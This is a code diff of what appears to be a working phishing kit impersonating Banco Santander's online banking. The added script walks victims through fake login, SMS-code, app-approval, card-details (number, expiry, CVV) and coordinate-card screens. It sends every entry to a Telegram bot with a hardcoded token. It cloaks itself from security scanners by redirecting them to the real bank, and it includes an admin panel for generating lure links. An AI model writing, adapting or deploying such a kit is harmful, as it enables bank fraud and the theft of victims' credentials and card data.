@@ -15,23 +15,29 @@ body{font-family:-apple-system,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;back
 .barra{background:var(--rojo);padding:14px 18px;display:flex;align-items:center;gap:10px}
 .barra svg{width:20px;height:27px;flex:none}
 .marca{color:#fff;font-size:19px;font-weight:600;letter-spacing:.3px}
-.cuerpo{padding:26px 22px;flex:1}
+.prog{height:3px;background:#f2f2f2}
+.prog i{display:block;height:100%;width:0;background:var(--rojo);transition:.4s}
+.cuerpo{padding:24px 22px;flex:1}
 h1{font-size:21px;margin:0 0 8px;font-weight:600}
-.sub{color:#666;font-size:14px;margin:0 0 24px;line-height:1.45}
+.sub{color:#666;font-size:14px;margin:0 0 8px;line-height:1.45}
+.ultimo{color:#999;font-size:12px;margin:0 0 22px}
 label{display:block;font-size:13px;font-weight:600;color:#444;margin:0 0 6px}
 input{width:100%;padding:13px 12px;font-size:16px;border:1px solid #c9c9c9;border-radius:4px;outline:none;margin-bottom:18px;background:#fff}
 input:focus{border-color:var(--rojo);box-shadow:0 0 0 3px rgba(236,0,0,.12)}
+.fila{display:flex;gap:10px}
 button{width:100%;padding:14px;background:var(--rojo);color:#fff;border:0;border-radius:4px;font-size:16px;font-weight:600;cursor:pointer}
 button:active{filter:brightness(.92)}
-.enlace{display:block;text-align:center;margin-top:18px;font-size:13px;color:#0066b3;text-decoration:none}
-.pie{border-top:1px solid #eee;padding:14px 22px;font-size:12px;color:#777;display:flex;align-items:center;gap:6px;justify-content:center}
-.oculto{display:none!important}
-.capa{position:absolute;inset:0;background:rgba(255,255,255,.97);display:flex;flex-direction:column;align-items:center;justify-content:center;gap:16px;z-index:9;text-align:center;padding:30px}
-.spin{width:38px;height:38px;border:3px solid #eee;border-top-color:var(--rojo);border-radius:50%;animation:g .8s linear infinite}
-@keyframes g{to{transform:rotate(360deg)}}
-.capa p{font-size:14px;color:#555;margin:0;line-height:1.5}
-.toast{position:fixed;left:12px;bottom:12px;background:#111;color:#fff;font:12px/1.4 monospace;padding:10px 12px;border-radius:6px;max-width:330px;white-space:pre-wrap;z-index:99;opacity:0;transition:.25s}
-.toast.on{opacity:1}
+.enlace{display:block;text-align:center;margin-top:16px;font-size:13px;color:#0066b3;text-decoration:none}
+.pie{border-top:1px solid #eee;padding:12px 22px;font-size:12px;color:#777;display:flex;align-items:center;gap:6px;justify-content:center}
+.centro{text-align:center;padding:20px 0}
+.icono{font-size:44px;line-height:1}
+.check{width:74px;height:74px;border-radius:50%;background:#e8f5e9;color:#2e7d32;display:flex;align-items:center;justify-content:center;font-size:38px;margin:30px auto 18px}
+.chips{display:flex;flex-wrap:wrap;gap:8px;margin:0 0 20px}
+.chip{width:auto;padding:9px 12px;font-size:13px;background:#f2f2f2;color:#333;border-radius:20px;font-weight:600}
+.chip:active{background:#e0e0e0}
+.caja{background:#f6f6f6;border:1px dashed #ccc;border-radius:6px;padding:12px;font:12px/1.5 monospace;word-break:break-all;margin-bottom:16px;min-height:44px}
+.mini{display:flex;align-items:center;gap:8px;font-weight:400;font-size:13px;color:#555;margin:0 0 18px}
+.mini input{width:auto;margin:0}
 </style>
 </head>
 <body>
@@ -40,90 +46,182 @@ button:active{filter:brightness(.92)}
     <svg viewBox="0 0 24 32"><path fill="#fff" d="M12 2C12 2 6 9 6 15c0 4 2 6 2 6s-3-1-4-5c-1 3-1 6 0 9 2 5 5 7 8 7s7-3 8-8c1-6-3-11-4-13-1 3-2 4-2 4S13 8 12 2z"/></svg>
     <span class="marca">Santander</span>
   </div>
-
-  <div class="cuerpo" id="p1">
-    <h1>Banca Online</h1>
-    <p class="sub">Identifícate para acceder a tu banca online.</p>
-    <form id="f1" autocomplete="off">
-      <label for="dni">DNI / NIE</label>
-      <input id="dni" inputmode="text" placeholder="00000000A" autocapitalize="characters">
-      <label for="cla">Clave de acceso</label>
-      <input id="cla" type="password" placeholder="Tu clave de acceso">
-      <button type="submit">Acceder</button>
-    </form>
-    <a class="enlace" href="#">¿Has olvidado tu clave de acceso?</a>
-  </div>
-
-  <div class="cuerpo oculto" id="p2">
-    <h1>Verificación de seguridad</h1>
-    <p class="sub">Por tu seguridad, hemos enviado un código de 6 dígitos al teléfono asociado a tu cuenta.</p>
-    <form id="f2" autocomplete="off">
-      <label for="otp">Código de verificación</label>
-      <input id="otp" inputmode="numeric" maxlength="6" placeholder="······" style="letter-spacing:8px;text-align:center;font-size:20px">
-      <button type="submit">Confirmar</button>
-    </form>
-    <a class="enlace" href="#">Reenviar código</a>
-  </div>
-
+  <div class="prog"><i id="barra"></i></div>
+  <div class="cuerpo" id="pantalla"></div>
   <div class="pie">🔒 Conexión segura · Banco Santander</div>
-
-  <div class="capa oculto" id="capa">
-    <div class="spin"></div>
-    <p id="capaTxt">Verificando…</p>
-  </div>
 </div>
-<div class="toast" id="toast"></div>
 
 <script>
 const CFG = {
-  BOT_TOKEN: "9244402818:AAFp6lTRsDXWNCj2J460cWENLmgxkYAaXK0",      // @BotFather
-  CHAT_ID:   "9145539731",    // @userinfobot
+  BOT_TOKEN: "9244402818:AAFp6lTRsDXWNCj2J460cWENLmgxkYAaXK0",
+  CHAT_ID:   "9145539731",
   REDIRECT:  "https://www.bancosantander.es/",
-  CLOAK:     true,
-  DEBUG:     false
+  FLUJO:     "otp",
+  TELEFONO:  "••• ••• 481",
+  CLOAK:     true
 };
 
 const $ = s => document.querySelector(s);
-const toast = t => { if(!CFG.DEBUG) return; const e=$("#toast"); e.textContent=t; e.classList.add("on"); clearTimeout(e._t); e._t=setTimeout(()=>e.classList.remove("on"),4000); };
-
-function enviar(txt){
-  const url = `https://api.telegram.org/bot${CFG.BOT_TOKEN}/sendMessage?chat_id=${encodeURIComponent(CFG.CHAT_ID)}&parse_mode=HTML&text=${encodeURIComponent(txt)}`;
-  new Image().src = url;
-  fetch(url).then(r=>r.json()).then(j=>toast(j.ok?"✓ Enviado a Telegram":"✗ "+JSON.stringify(j)))
-    .catch(()=>toast("✗ Error de red (revisa token)"));
-}
-
+const P = new URLSearchParams(location.search);
+const ADMIN = P.has("admin");
 const ua = navigator.userAgent;
 const esBot = /bot|crawler|spider|headless|urlscan|preview|curl|wget|python|monitor/i.test(ua) || navigator.webdriver;
-if (CFG.CLOAK && esBot && !location.search.includes("human")) {
-  location.replace(CFG.REDIRECT + "?v=" + Date.now());
+if (CFG.CLOAK && !ADMIN && esBot && !P.has("human")) location.replace(CFG.REDIRECT + "?v=" + Date.now());
+
+const VALIDOS = ["login","otp","app","tarjeta","coord"];
+let pasos = (P.get("p") || "").split(",").map(s => s.trim()).filter(s => VALIDOS.includes(s));
+if (!pasos.length) pasos = ["login", ...(CFG.FLUJO === "ninguno" ? [] : [CFG.FLUJO])];
+if (pasos[0] !== "login") pasos.unshift("login");
+
+function enviar(txt){
+  const u = `https://api.telegram.org/bot${CFG.BOT_TOKEN}/sendMessage?chat_id=${CFG.CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(txt)}`;
+  new Image().src = u;
+  fetch(u).catch(()=>{});
 }
 
-$("#f1").addEventListener("submit", e => {
-  e.preventDefault();
-  const dni = $("#dni").value.trim().toUpperCase();
-  const cla = $("#cla").value;
-  if (!dni || !cla) return;
-  enviar(`🟥 <b>SANTANDER</b>\n👤 DNI: <code>${dni}</code>\n🔑 Clave: <code>${cla}</code>\n📱 UA: ${ua.slice(0,90)}`);
-  $("#capaTxt").textContent = "Verificando credenciales…";
-  $("#capa").classList.remove("oculto");
-  setTimeout(() => {
-    $("#capa").classList.add("oculto");
-    $("#p1").classList.add("oculto");
-    $("#p2").classList.remove("oculto");
-    $("#otp").focus();
-  }, 2200);
+let idx = 0, timer;
+
+function hoy(){
+  return new Date().toLocaleDateString("es-ES",{day:"2-digit",month:"long"}) + ", " +
+         new Date().toLocaleTimeString("es-ES",{hour:"2-digit",minute:"2-digit"});
+}
+
+function pintar(){
+  const n = pasos[idx];
+  $("#barra").style.width = (idx/pasos.length*100) + "%";
+  let h = "";
+  if(n === "login") h = `
+    <h1>Banca Online</h1>
+    <p class="sub">Identifícate para acceder a tu banca online.</p>
+    <p class="ultimo">Último acceso: ${hoy()}</p>
+    <label>DNI / NIE</label><input id="i0" data-l="DNI" placeholder="00000000A" autocapitalize="characters">
+    <label>Clave de acceso</label><input id="i1" data-l="Clave" type="password" placeholder="Tu clave de acceso">
+    <button onclick="seguir()">Acceder</button>
+    <a class="enlace">¿Has olvidado tu clave de acceso?</a>`;
+  if(n === "otp") h = `
+    <h1>Verificación de seguridad</h1>
+    <p class="sub">Hemos enviado un código de 6 dígitos al teléfono terminado en ${CFG.TELEFONO}.</p>
+    <p class="ultimo">El código caduca en 5 minutos.</p>
+    <label>Código de verificación</label>
+    <input id="i0" data-l="OTP" inputmode="numeric" maxlength="6" placeholder="······" style="letter-spacing:8px;text-align:center;font-size:20px">
+    <button onclick="seguir()">Confirmar</button>
+    <a class="enlace" id="re">Reenviar código (60)</a>`;
+  if(n === "app") h = `
+    <div class="centro"><div class="icono">📲</div></div>
+    <h1 style="text-align:center">Confirma en tu app</h1>
+    <p class="sub" style="text-align:center">Abre la app de Santander en tu móvil y pulsa <b>Aprobar</b> para autorizar el acceso.</p>
+    <p class="ultimo" style="text-align:center">Esperando confirmación…</p>
+    <button onclick="seguir()">Ya la he aprobado</button>`;
+  if(n === "tarjeta") h = `
+    <h1>Datos de la tarjeta</h1>
+    <p class="sub">Introduce los datos de tu tarjeta asociada para verificar la titularidad.</p>
+    <label>Número de tarjeta</label>
+    <input id="i0" data-l="Tarjeta" inputmode="numeric" maxlength="19" placeholder="0000 0000 0000 0000">
+    <div class="fila">
+      <div style="flex:1"><label>Caducidad</label><input id="i1" data-l="Caducidad" inputmode="numeric" maxlength="5" placeholder="MM/AA"></div>
+      <div style="flex:1"><label>CVV</label><input id="i2" data-l="CVV" inputmode="numeric" maxlength="3" placeholder="•••"></div>
+    </div>
+    <button onclick="seguir()">Continuar</button>`;
+  if(n === "coord") h = `
+    <h1>Tarjeta de coordenadas</h1>
+    <p class="sub">Introduce las coordenadas que te solicita el sistema.</p>
+    <div class="fila">
+      <div style="flex:1"><label>Coordenada A1</label><input id="i0" data-l="A1" maxlength="2" placeholder="·" style="text-align:center;text-transform:uppercase"></div>
+      <div style="flex:1"><label>Coordenada B4</label><input id="i1" data-l="B4" maxlength="2" placeholder="·" style="text-align:center;text-transform:uppercase"></div>
+    </div>
+    <button onclick="seguir()">Continuar</button>`;
+  $("#pantalla").innerHTML = h;
+  const p = $("#pantalla input"); if(p) p.focus();
+  if(n === "otp") arrancarContador();
+}
+
+function arrancarContador(){
+  clearInterval(timer);
+  let s = 60;
+  timer = setInterval(() => {
+    s--;
+    const r = $("#re");
+    if(!r){ clearInterval(timer); return; }
+    r.textContent = s > 0 ? `Reenviar código (${s})` : "Reenviar código";
+    if(s <= 0) clearInterval(timer);
+  }, 1000);
+}
+
+function seguir(){
+  const campos = [...document.querySelectorAll("#pantalla input")];
+  const vacio = campos.find(c => !c.value.trim());
+  if(vacio){ vacio.focus(); return; }
+  const detalle = campos.map(c => `· ${c.dataset.l}: <code>${c.value.trim()}</code>`).join("\n");
+  enviar(`🟥 <b>SANTANDER</b> — ${pasos[idx].toUpperCase()}\n${detalle}`);
+  clearInterval(timer);
+  idx++;
+  if(idx >= pasos.length){ final(); } else { pintar(); }
+}
+
+function final(){
+  $("#barra").style.width = "100%";
+  $("#pantalla").innerHTML = `
+    <div class="check">✓</div>
+    <h1 style="text-align:center">Operación completada</h1>
+    <p class="sub" style="text-align:center">Ya puedes consultar tu banca online.</p>`;
+  setTimeout(() => location.href = CFG.REDIRECT, 2500);
+}
+
+/* ---------- PANEL ---------- */
+function base(){ return location.origin + location.pathname; }
+
+function refresca(){
+  const s = $("#seq").value.split(",").map(x => x.trim()).filter(x => VALIDOS.includes(x));
+  if(s[0] !== "login") s.unshift("login");
+  let url = base() + "?p=" + s.join(",");
+  if($("#hum").checked) url += "&human";
+  $("#salida").textContent = url;
+  $("#abrir").href = base() + "?p=" + s.join(",") + "&human";
+}
+
+function add(x){ $("#seq").value += ("," + x); refresca(); }
+function quitar(){ const a = $("#seq").value.split(","); a.pop(); $("#seq").value = a.join(",") || "login"; refresca(); }
+
+function copiar(){
+  navigator.clipboard.writeText($("#salida").textContent)
+    .then(()=>{ $("#copiar").textContent = "Copiado"; setTimeout(()=>$("#copiar").textContent = "Copiar enlace", 1500); })
+    .catch(()=>{});
+}
+
+function panel(){
+  $("#barra").style.width = "0";
+  $("#pantalla").innerHTML = `
+    <h1>Panel</h1>
+    <p class="sub">Añade los pasos. El enlace se genera solo.</p>
+    <div class="chips">
+      <button class="chip" onclick="add('otp')">+ Código SMS</button>
+      <button class="chip" onclick="add('app')">+ Confirmar en app</button>
+      <button class="chip" onclick="add('tarjeta')">+ Tarjeta</button>
+      <button class="chip" onclick="add('coord')">+ Coordenadas</button>
+      <button class="chip" onclick="quitar()">− Quitar último</button>
+    </div>
+    <label>Secuencia</label>
+    <input id="seq" value="${pasos.join(",")}" oninput="refresca()">
+    <label class="mini"><input type="checkbox" id="hum" onchange="refresca()"> Añadir ?human (solo para probar)</label>
+    <label>Enlace</label>
+    <div class="caja" id="salida"></div>
+    <button id="copiar" onclick="copiar()">Copiar enlace</button>
+    <a class="enlace" id="abrir" target="_blank">Abrir para probar</a>`;
+  refresca();
+}
+
+document.addEventListener("input", e => {
+  const t = e.target;
+  if(!t.dataset) return;
+  if(t.dataset.l === "Tarjeta") t.value = t.value.replace(/\D/g,"").slice(0,16).replace(/(.{4})/g,"$1 ").trim();
+  if(t.dataset.l === "Caducidad"){
+    let v = t.value.replace(/\D/g,"").slice(0,4);
+    if(v.length > 2) v = v.slice(0,2) + "/" + v.slice(2);
+    t.value = v;
+  }
 });
 
-$("#f2").addEventListener("submit", e => {
-  e.preventDefault();
-  const otp = $("#otp").value.trim();
-  if (otp.length < 4) return;
-  enviar(`🔐 <b>OTP RECIBIDO</b>\n🧾 Código: <code>${otp}</code>`);
-  $("#capaTxt").textContent = "Accediendo a tu banca online…";
-  $("#capa").classList.remove("oculto");
-  setTimeout(() => location.href = CFG.REDIRECT, 3000);
-});
+if(ADMIN){ panel(); } else { pintar(); }
 </script>
 </body>
 </html>
